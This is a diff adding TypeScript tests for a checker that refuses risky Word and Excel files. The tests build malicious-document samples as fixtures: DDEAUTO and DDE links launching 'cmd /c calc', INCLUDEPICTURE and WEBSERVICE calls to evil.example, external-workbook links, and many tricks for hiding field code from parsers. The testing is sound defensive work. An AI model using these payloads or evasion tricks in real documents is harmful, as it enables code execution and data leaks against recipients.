@@ -624,3 +624,220 @@ describe("PRD-001.R65 review: XML parts are read lazily and capped", () => {
     await annotate(notes.join("; "));
   }, 60_000);
 });
+
+describe("TASK-028: Office checks read what Office reads", () => {
+  const MC = 'xmlns:mc="http://schemas.openxmlformats.org/markup-compatibility/2006" xmlns:zz="urn:zz" mc:Ignorable="zz"';
+  const WNS = "http://schemas.openxmlformats.org/wordprocessingml/2006/main";
+  const MARKUP = "docx contains a field in markup the check cannot read";
+  const UNREADABLE = "docx has an unreadable XML part";
+  const word = (inner: string, root = MC): Buffer => docx(`<w:document ${W} ${root}><w:body><w:p>${inner}</w:p></w:body></w:document>`);
+  const run = (code: string, tag = "w:instrText"): string => `<w:r><${tag} xml:space="preserve">${code}</${tag}></w:r>`;
+  const mark = (kind: string): string => `<w:r><w:fldChar w:fldCharType="${kind}"/></w:r>`;
+  const [B, S, E] = [mark("begin"), mark("separate"), mark("end")];
+  const field = (...code: string[]): string => `${B}${code.join("")}${S}<w:r><w:t>1</w:t></w:r>${E}`;
+  const branches = (choice: string, fallback: string): string => `<mc:AlternateContent><mc:Choice Requires="zz">${choice}</mc:Choice><mc:Fallback>${fallback}</mc:Fallback></mc:AlternateContent>`;
+  const fallback = (inner: string): string => branches("<w:r/>", inner);
+  const box = (body: string): string => `<w:r><w:drawing><wps:txbx xmlns:wps="urn:wps"><w:txbxContent><w:p>${body}</w:p></w:txbxContent></wps:txbx></w:drawing></w:r>`;
+  const PICTURE = ' INCLUDEPICTURE "http://evil.example/t.png" \\d ';
+  const DDE = ' DDEAUTO cmd "/c calc" ';
+
+  it("TASK-028 AC-1 (PRD-001.R65): a field lies within one scope, any element not WordprocessingML, and in the tracked change it begins in", () => {
+    const hidden = [
+      // Code, or a mark, inside a branch, an ignorable element, a foreign element or a tracked change, for a field open outside it.
+      field(fallback(run(" REF a ")), run(PICTURE)),
+      field(branches(run(" REF a "), run(PICTURE))),
+      field(`<zz:skip>${run(" REF a ")}</zz:skip>`, run(PICTURE)),
+      field(`<yy:skip xmlns:yy="urn:zz">${run(" REF a ")}</yy:skip>`, run(PICTURE)),
+      field(`<skip xmlns="urn:zz">${run(" REF a ")}</skip>`, run(PICTURE)),
+      field(`<zz:r xmlns:zz="${WNS}"><w:instrText> REF a </w:instrText></zz:r>`, run(PICTURE)),
+      `${B}${run(" REF a ")}${S}<w:r><w:t>1</w:t></w:r>${fallback(E + B)}${run(PICTURE)}${S}${E}`,
+      `${B}${run(" REF a ")}${S}<w:r><w:t>1</w:t></w:r>${fallback(E + B)}${run(DDE)}${S}${E}`,
+      `${B}${run(' HYPERLINK \\l a \\o "x ')}${fallback(run(' = " "file:///c:/windows/system32/calc.exe" '))}${S}${E}`,
+      `${B}<w:del w:id="1" w:author="a"><w:r><w:delInstrText> REF a </w:delInstrText></w:r></w:del>${run(PICTURE)}${S}${E}`,
+      `${B}<w:ins w:id="1" w:author="a">${run(" REF a ")}</w:ins>${run(PICTURE)}${S}${E}`,
+      `${B}${run(" REF a ")}${S}<w:ins w:id="1" w:author="a">${E}${B}</w:ins>${run(PICTURE)}${S}${E}`,
+    ];
+    for (const inner of hidden) expect(check("docx", word(inner)), inner).toBe(MARKUP);
+    // A field begun inside a scope and left open at its end.
+    expect(check("docx", word(`<zz:a>${B}${run(" PAGE ")}</zz:a>${S}${E}`))).toBe(MARKUP);
+    // A whole field inside a scope is checked when the scope ends.
+    expect(check("docx", word(branches(field(run(PICTURE)), field(run(" PAGE ")))))).toBe(`docx ${REMOTE}`);
+    expect(check("docx", word(`<w:del w:id="1" w:author="a">${field(run(PICTURE, "w:delInstrText"))}</w:del>`))).toBe(`docx ${REMOTE}`);
+    // Inside another field's code only IF, = and COMPARE may hold a field, across a scope too.
+    const NESTED = "docx builds a field's name or hyperlink from another field";
+    expect(check("docx", word(`${B}${run(" REF a ")}${box(field(run(" PAGE ")))}${S}${E}`))).toBe(NESTED);
+    expect(check("docx", word(`${B}${run(" REF a ")}${fallback(B)}${run(PICTURE)}${S}${E}${E}`))).toBe(NESTED);
+    expect(check("docx", word(`${B}${run(" REF a ")}<mc:AlternateContent><mc:Choice Requires="wps">${B}</mc:Choice></mc:AlternateContent>${run(PICTURE)}${S}${E}${E}`))).toBe(NESTED);
+    const pass = [
+      // A text box's page number, in both branches, as Word writes it; one in a field's result; a whole field inserted or deleted with tracking on.
+      branches(box(field(run(" PAGE "))), box(field(run(" PAGE ")))),
+      `${B}${run(" TOC \\o ")}${S}${box(field(run(" PAGE ")))}${E}`,
+      `<w:ins w:id="1" w:author="a">${field(run(" PAGE "))}</w:ins>`,
+      `<w:del w:id="1" w:author="a">${B}${run(" PAGE ", "w:delInstrText")}${S}<w:r><w:delText>1</w:delText></w:r>${E}</w:del>`,
+      field(run(" PAGE "), "<zz:empty/>", run(" \\* Arabic ")),
+    ];
+    for (const inner of pass) expect(check("docx", word(inner)), inner).toBeUndefined();
+  });
+
+  it("TASK-028 AC-1 (PRD-001.R65): a field's marks and code lie in the tracked change it begins in; content controls and table cells are scopes", () => {
+    const INS = (inner: string, author = "a"): string => `<w:ins w:id="1" w:author="${author}" w:date="2026-01-01T00:00:00Z">${inner}</w:ins>`;
+    const DEL = (inner: string): string => `<w:del w:id="2" w:author="a" w:date="2026-01-01T00:00:00Z">${inner}</w:del>`;
+    const paragraphs = (...inner: string[]): Buffer => docx(`<w:document ${W} ${MC}><w:body>${inner.map((p) => `<w:p>${p}</w:p>`).join("")}</w:body></w:document>`);
+    // A table of contents inserted or deleted with tracking on spans paragraphs, one tracked change each; a field split over wrappers per run.
+    expect(check("docx", paragraphs(INS(`${B}${run(' TOC \\o "1-3" ')}${S}`), INS("<w:r><w:t>Intro</w:t></w:r>"), INS(E)))).toBeUndefined();
+    expect(check("docx", paragraphs(DEL(`${B}${run(' TOC \\o "1-3" ', "w:delInstrText")}${S}`), DEL("<w:r><w:delText>Intro</w:delText></w:r>"), DEL(E)))).toBeUndefined();
+    expect(check("docx", word(`${DEL(`${B}${run(" PAGE ", "w:delInstrText")}${S}`)}${DEL(E)}`))).toBeUndefined();
+    // The mark ending a field's code lies in the begin's element too: rejecting the element holding it would join the code to what follows.
+    expect(check("docx", word(`${DEL(`${B}${run(" PAGE ", "w:delInstrText")}`)}${DEL(S)}${DEL(E)}`))).toBe(MARKUP);
+    expect(check("docx", word(`${INS(`${B}${run(" PAGE ")}`)}${INS(E)}`))).toBe(MARKUP);
+    // A field's code lies in the element its begin lies in: rejecting the element holding one field's end and the next one's begin must not leave code behind.
+    expect(check("docx", word(`${DEL(B)}${DEL(run(" PAGE ", "w:delInstrText"))}${DEL(S)}${DEL(E)}`))).toBe(MARKUP);
+    expect(check("docx", word(`${INS(`${B}${run(" REF a ")}${S}`)}${INS(`${E}${B}`)}${INS(`${run(PICTURE)}${S}${E}`)}`))).toBe(MARKUP);
+    // Tracked changes nest at most 16 deep, and a long author costs linear work.
+    expect(check("docx", word(`${"<w:ins w:id=\"1\" w:author=\"a\">".repeat(17)}${field(run(" PAGE "))}${"</w:ins>".repeat(17)}`))).toBe(MARKUP);
+    const author = "a".repeat(100_000);
+    expect(check("docx", word(`<w:ins w:id="1" w:author="${author}">${B}${run(" PAGE ")}${S}</w:ins>${`<w:ins w:id="2" w:author="${author}"><w:r><w:t>x</w:t></w:r></w:ins>`.repeat(20)}<w:ins w:id="3" w:author="${author}">${E}</w:ins>`))).toBeUndefined();
+    expect(check("docx", word(`${INS(`${B}${run(' HYPERLINK "https://a.example/" ')}${S}`)}${INS(`<w:r><w:t>a</w:t></w:r>${E}`)}`))).toBeUndefined();
+    expect(check("docx", word(`${INS(`${B}${run(' HYPERLINK "https://a.example/" ')}`)}${INS(`${S}<w:r><w:t>a</w:t></w:r>${E}`)}`))).toBe(MARKUP);
+    // A mark or code in another tracked change, or none.
+    expect(check("docx", word(`${INS(`${B}${run(" REF a ")}`)}${INS(run(PICTURE), "b")}${S}${E}`))).toBe(MARKUP);
+    expect(check("docx", word(`${INS(B)}${run(PICTURE)}${S}${E}`))).toBe(MARKUP);
+    // Rejecting one element of a same-author change must not leave part of a code: a field's code lies in one tracked-change element.
+    expect(check("docx", word(`${INS(B)}${INS(run(" REF a "))}${INS(`${run(PICTURE)}${S}${E}`)}`))).toBe(MARKUP);
+    // The key covers every enclosing change, and a change names its author and date once.
+    expect(check("docx", word(`${INS(`${B}${run(" REF a ")}`)}${DEL(INS(`${S}${E}`))}`))).toBe(MARKUP);
+    expect(check("docx", word(`<w:ins w:id="1" w:author="a" zz:author="b">${field(run(" PAGE "))}</w:ins>`))).toBe("docx has an element naming one attribute twice");
+    // A bound content control's content is replaced on open; a deleted table row's cells are dropped on accept.
+    const bound = (inner: string): string => `<w:sdt><w:sdtPr><w:dataBinding w:xpath="/a" w:storeItemID="{0}"/><w:text/></w:sdtPr><w:sdtContent>${inner}</w:sdtContent></w:sdt>`;
+    expect(check("docx", word(`${B}${bound(run(" REF a "))}${run(PICTURE)}${S}${E}`))).toBe(MARKUP);
+    expect(check("docx", word(`${B}${run(" REF a ")}${S}${bound(`${E}${B}${run(" REF b ")}`)}${run(PICTURE)}${S}${E}`))).toBe(MARKUP);
+    expect(check("docx", word(bound(field(run(" PAGE ")))))).toBeUndefined();
+    const row = `<w:tbl><w:tr><w:trPr><w:del w:id="1" w:author="a"/></w:trPr><w:tc><w:p>${run(" REF a ")}</w:p></w:tc></w:tr></w:tbl>`;
+    expect(check("docx", docx(`<w:document ${W}><w:body><w:p>${B}</w:p>${row}<w:p>${run(PICTURE)}${S}${E}</w:p></w:body></w:document>`))).toBe(MARKUP);
+    // `w` names one WordprocessingML namespace throughout a part.
+    const strict = "http://purl.oclc.org/ooxml/wordprocessingml/main";
+    expect(check("docx", word(`${B}<w:r xmlns:w="${strict}"><w:instrText> REF a </w:instrText></w:r>${run(PICTURE)}${S}${E}`, `${MC} xmlns:s="${strict}"`))).toBe(MARKUP);
+    expect(check("docx", docx(`<w:document xmlns:w="${strict}"><w:body><w:p>${field(run(" PAGE "))}</w:p></w:body></w:document>`))).toBeUndefined();
+  });
+
+  it("TASK-028 AC-2 (PRD-001.R65): a field mark's type is begin, separate or end, spelled exactly", () => {
+    // A reader may skip another spelling, so the check would end a field the reader keeps open.
+    for (const kind of ["END", " end ", "Separate", "stop", ""]) {
+      expect(check("docx", word(`${B}${run(" PAGE ")}${mark(kind)}`)), kind).toBe(MARKUP);
+    }
+    expect(check("docx", word(`${B}${run(" PAGE ")}<w:r><w:fldChar/></w:r>${E}`))).toBe(MARKUP);
+    expect(check("docx", word(field(run(" PAGE "))))).toBeUndefined();
+  });
+
+  it("TASK-028 AC-2 (PRD-001.R65): field code is text alone from one kind of w: element, w names WordprocessingML exactly, and elements nest", () => {
+    expect(check("docx", word(field(`<w:r><w:instrText><zz:x/>${PICTURE}</w:instrText></w:r>`)))).toBe(MARKUP);
+    expect(check("docx", word(field(run(" REF a ", "zz:instrText"), run(PICTURE))))).toBe(MARKUP);
+    expect(check("docx", word(field(run(" REF a ", "w:delInstrText"), run(PICTURE))))).toBe(MARKUP);
+    expect(check("docx", word(field(run(PICTURE, "w:delInstrText"))))).toBe(`docx ${REMOTE}`);
+    expect(check("docx", word(field(run(" PAGE ", "w:delInstrText"))))).toBeUndefined();
+    expect(check("docx", docx(`<w:document xmlns:w="urn:zz"><w:body><w:p>${field(run(" PAGE "))}</w:p></w:body></w:document>`))).toBe(MARKUP);
+    expect(check("docx", word(`<zz:x xmlns:w="urn:zz">${field(run(" PAGE "))}</zz:x>`))).toBe(MARKUP);
+    expect(check("docx", word(`<w:r xmlns:w=" ${WNS}">${run(" PAGE ")}</w:r>`))).toBe(MARKUP);
+    expect(check("docx", word(`<instrText xmlns="${WNS}"> PAGE </instrText>`))).toBe(MARKUP);
+    // Element and attribute names are case-sensitive: Word ignores any other spelling, so the check does not read one.
+    expect(check("docx", word(field("<w:r><w:INSTRTEXT> REF a </w:INSTRTEXT></w:r>", run(PICTURE))))).toBe(MARKUP);
+    expect(check("docx", word(`${B}${run(" REF a ")}<w:r><w:fldChar w:FldCharType="end"/></w:r>${run(PICTURE)}${S}${E}`))).toBe(MARKUP);
+    expect(check("docx", word('<w:fldSimple w:INSTR=" PAGE "/>'))).toBe(MARKUP);
+    // The spelling is read from the attribute names, not the tag's text: a decoy inside another attribute's value does not pass.
+    expect(check("docx", word(`${B}${run(" REF a ")}<w:r><w:fldChar zz:x=" w:fldCharType=" W:FLDCHARTYPE="end"/></w:r>${run(PICTURE)}${S}${E}`))).toBe(MARKUP);
+    expect(check("docx", word(`<w:ins w:id="1" w:AUTHOR="a">${field(run(" PAGE "))}</w:ins>`))).toBe(MARKUP);
+    expect(check("docx", word(`${B}<w:INS w:id="1" w:author="a">${run(" REF a ")}</w:INS>${run(PICTURE)}${S}${E}`))).toBe(MARKUP);
+    expect(check("docx", word(field(`<W:r><w:instrText> REF a </w:instrText></W:r>`, run(PICTURE))))).toBe(MARKUP);
+    expect(check("docx", word(`<mc:AlternateContent><mc:Choice Requires="zz"></mc:Fallback>${field(run(PICTURE))}</mc:Choice></mc:AlternateContent>`))).toBe(UNREADABLE);
+    expect(check("docx", docx(`<w:document ${W}><w:body>`))).toBe(UNREADABLE);
+    expect(check("docx", docx(`<w:document ${W}/><w:x/>`))).toBe(UNREADABLE);
+    // A legacy VML part, which Office writes loosely, need not nest but holds no field.
+    const vml = (data: string): Buffer => docx(`<w:document ${W}/>`, [{ name: "word/drawings/vmlDrawing1.vml", data }], ['<Default Extension="vml" ContentType="application/vnd.openxmlformats-officedocument.vmlDrawing"/>']);
+    expect(check("docx", vml("<xml><font>Button<br> two</font></xml>"))).toBeUndefined();
+    expect(check("docx", vml(`<xml ${W}><w:fldSimple w:instr=" PAGE "/></xml>`))).toBe(MARKUP);
+  });
+
+  const SHEET = "http://schemas.openxmlformats.org/spreadsheetml/2006/main";
+  const FORMULA = "xlsx has a formula that fetches, runs or links outside the file";
+  const FORMULA_MARKUP = "xlsx has a formula holding markup the check cannot read";
+  const WORKBOOK = "links external workbooks";
+  const sheet = (inner: string, root = ""): Buffer => xlsx([{ name: "xl/worksheets/sheet1.xml", data: `<worksheet xmlns="${SHEET}" ${root}>${inner}</worksheet>` }]);
+  const cell = (formula: string, root = ""): Buffer => sheet(`<sheetData><row r="1"><c r="A1"><f>${formula}</f><v>0</v></c></row></sheetData>`, root);
+
+  it("TASK-028 AC-3 (PRD-001.R65): a formula element holds text or elements, never both", () => {
+    for (const formula of ['1+<zz:x/>WEBSERVICE("http://evil.example/"&amp;A1)', 'WEB<zz:x/>SERVICE("http://evil.example/")', '<zz:x/>WEBSERVICE("http://evil.example/")', '<zz:x/> <zz:y/>WEBSERVICE("http://evil.example/")']) {
+      expect(check("xlsx", cell(formula, MC)), formula).toBe(FORMULA_MARKUP);
+    }
+    // An equation's fraction and an Excel 2010 validation list hold elements alone; each child is checked by its own name.
+    const fraction = '<m:f><m:fPr><m:type m:val="bar"/></m:fPr><m:num><m:r><m:t>1</m:t></m:r></m:num><m:den><m:r><m:t>2</m:t></m:r></m:den></m:f>';
+    expect(check("docx", docx(`<w:document ${W} xmlns:m="urn:m"><w:body><w:p><m:oMath>${fraction}</m:oMath></w:p></w:body></w:document>`))).toBeUndefined();
+    const validation = (list: string): Buffer =>
+      sheet(`<extLst><ext><x14:dataValidations xmlns:x14="urn:x14" xmlns:xm="urn:xm"><x14:dataValidation type="list"><x14:formula1>${list}</x14:formula1><xm:sqref>A1</xm:sqref></x14:dataValidation></x14:dataValidations></ext></extLst>`);
+    expect(check("xlsx", validation("<xm:f>Lists!$A$1:$A$5</xm:f>"))).toBeUndefined();
+    expect(check("xlsx", validation('<xm:f>WEBSERVICE("http://evil.example/")</xm:f>'))).toBe(FORMULA);
+    expect(check("xlsx", validation('<xm:f>Lists!A1</xm:f>WEBSERVICE("http://evil.example/")'))).toBe(FORMULA_MARKUP);
+    // The text of an element-only formula's descendants, joined, is checked too.
+    const unwrapped = ['<zz:x>WEBSERVICE("http://evil.example/"&amp;A1)</zz:x>', '<zz:x>WEB</zz:x><zz:x>SERVICE("http://evil.example/")</zz:x>', '<mc:AlternateContent><mc:Choice Requires="zz"><zz:x/></mc:Choice><mc:Fallback>WEBSERVICE("http://evil.example/"&amp;A1)</mc:Fallback></mc:AlternateContent>'];
+    unwrapped.push('<zz:f>WEB</zz:f><zz:x>SERVICE("http://evil.example/")</zz:x>', '<zz:f><zz:x>WEB</zz:x></zz:f><zz:y>SERVICE("http://evil.example/")</zz:y>');
+    // Quotes that pair only across pieces hide nothing: each piece is checked alone, and the joined text as written.
+    unwrapped.push('<zz:a>"</zz:a><zz:b>WEB</zz:b><zz:c>SERVICE("http://evil.example/")</zz:c><zz:d>"</zz:d>', '<zz:a>"x</zz:a><zz:b>"&amp;WEBSERVICE("http://evil.example/")&amp;"</zz:b><zz:c>"</zz:c>');
+    for (const formula of unwrapped) expect(check("xlsx", cell(formula, `${MC} mc:ProcessContent="zz:x"`)), formula).toBe(FORMULA);
+  });
+
+  it("TASK-028 AC-4 (PRD-001.R65): a Word mail merge, whose data source sits in attribute values, refuses", () => {
+    const settings = (inner: string): Buffer => docx("<w:document/>", [{ name: "word/settings.xml", data: `<w:settings ${W}><w:mailMerge>${inner}</w:mailMerge></w:settings>` }]);
+    for (const inner of ['<w:odso><w:udl w:val="Provider=SQLOLEDB;Data Source=example.com"/></w:odso>', '<w:connectString w:val="DSN=x"/><w:query w:val="SELECT * FROM t"/>', ""]) {
+      expect(check("docx", settings(inner)), inner).toBe("docx connects to external data");
+    }
+  });
+
+  it("TASK-028 AC-3 (PRD-001.R65): text joined into enclosing formulas is read again at most four times the part's length", () => {
+    // Each nesting level reads its children's text again; past the budget the formula refuses, so nesting costs linear work.
+    const nested = (depth: number): Buffer => cell(`${"<zz:f>".repeat(depth)}<zz:x>${"1".repeat(100_000)}</zz:x>${"</zz:f>".repeat(depth)}`, `${MC} mc:ProcessContent="zz:x"`);
+    expect(check("xlsx", nested(2))).toBeUndefined();
+    expect(check("xlsx", nested(8))).toBe(FORMULA_MARKUP);
+  });
+
+  it("TASK-028 AC-4 (PRD-001.R65): a formula naming another workbook, and a workbook link part, refuse", () => {
+    const refused = [
+      "'\\\\host\\share\\[b.xlsx]Sheet1'!A1",
+      "'http://evil.example/[b.xlsx]Sheet1'!A1",
+      "'C:\\x\\[b.xlsx]S' !A1",
+      "[1]Sheet1!A1",
+      "SUM([1]Sheet1!A1:A3)",
+      "[1]!Total",
+      "[b.xlsx]Sheet1!A1",
+      "[1]Sheet1:Sheet3!A1",
+      "SUM([b.xlsx]Sheet1:Sheet3!A1)",
+      "[1]शीट1!A1",
+      "[1]'My Sheet'!A1",
+      'Table1[a"b\'[c]+[1]Sheet1!A1+Table1[d"e]',
+      "'b.xlsx'!Total",
+      "b.xlsx!Total",
+      `'${"a".repeat(300)}'!A1`,
+      "'b.txt'!Total",
+      "b.slk!Total",
+      `${"a".repeat(300)}.xlsx!Total`,
+      "[1]Sheet1![x]",
+    ];
+    for (const formula of refused) expect(check("xlsx", cell(formula)), formula).toBe(FORMULA);
+    const passed = [
+      "Table1[[#This Row],[Price]]*2",
+      "[@Price]*[@Qty]",
+      "SUM(Table1[Price])",
+      "SUM(Table1[It's a/b])",
+      "'My Sheet'!A1",
+      "'Q1 ''24'!B2+Sheet2!A1",
+      "SUM('Jan 2024:Mar 2024'!A1)",
+      'IF(A1="[x]",1,2)',
+    ];
+    for (const formula of passed) expect(check("xlsx", cell(formula)), formula).toBeUndefined();
+    // Prose with an apostrophe in a `val` or `value` attribute is no sheet name; OpenFormula's `!` is intersection.
+    expect(check("xlsx", sheet(`<autoFilter ref="A1:A9"><filterColumn colId="0"><filters><filter val="O'Brien/Smith"/></filters></filterColumn></autoFilter>`))).toBeUndefined();
+    expect(check("docx", docx(`<w:document ${W}><w:body><w:sdt><w:sdtPr><w:alias w:val="Client's name / address"/></w:sdtPr></w:sdt></w:body></w:document>`))).toBeUndefined();
+    expect(check("ods", odf("application/vnd.oasis.opendocument.spreadsheet", [{ name: "styles.xml", data: '<office:document-styles><table:table-cell table:formula="of:=[.A1:.C4]![.B1:.B5]"/></office:document-styles>' }]))).toBeUndefined();
+    expect(check("xlsx", xlsx([{ name: "xl/misc/e1.xml", data: '<externalLink><ddeLink ddeService="cmd" ddeTopic="/c calc"/></externalLink>' }]))).toContain(WORKBOOK);
+    expect(check("xlsx", xlsx([{ name: "xl/misc/e1.xml", data: "<externalLink><externalBook/></externalLink>" }]))).toContain(WORKBOOK);
+    expect(check("xlsx", xlsx([rels("xl/_rels/workbook.xml.rels", `<Relationship Id="rId1" Type="${R}/externalLink" Target="misc/e1.xml"/>`), { name: "xl/misc/e1.xml", data: "<externalLink/>" }]))).toContain(WORKBOOK);
+  });
+});
